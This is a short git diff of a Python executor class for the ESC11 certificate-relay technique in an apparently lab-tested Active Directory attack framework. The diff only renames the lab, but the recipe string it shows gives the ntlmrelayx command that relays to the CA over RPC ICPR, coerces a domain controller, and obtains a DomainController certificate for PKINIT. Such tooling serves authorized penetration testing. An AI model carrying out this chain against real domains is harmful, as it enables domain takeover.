@@ -16,7 +16,7 @@ the mutating VERIFIED rollback (destroy the issued .pfx/.ccache), the
 composed-rollback deferral -- is inherited unchanged from ESC8's base.
 
 The RPC relay, certificate issuance, PKINIT, and key-material rollback were
-proved in the owned GOAD ESSOS lab on 29 Nov 2026. ESC11 adds one param,
+proved in the authorized lab on 29 Nov 2026. ESC11 adds one param,
 ``ca`` (the issuing CA name, required by ``-icpr-ca-name``).
 """
 from __future__ import annotations
@@ -30,7 +30,7 @@ from .esc8 import _ADCSRelayFrontExecutor, _SMB_ONLY_LISTENER, _relay_binary
 
 class ESC11Executor(_ADCSRelayFrontExecutor):
     technique = "ESC11"
-    recipe_ref = ("GOAD-verified ESC11: ntlmrelayx -t rpc://<ca_host> "
+    recipe_ref = ("Lab-verified ESC11: ntlmrelayx -t rpc://<ca_host> "
                   "-rpc-mode ICPR -icpr-ca-name <ca> --adcs "
                   "--template DomainController; coerce <victim_dc> to local SMB "
                   "listener; PKINIT with issued pfx; destroy key material")
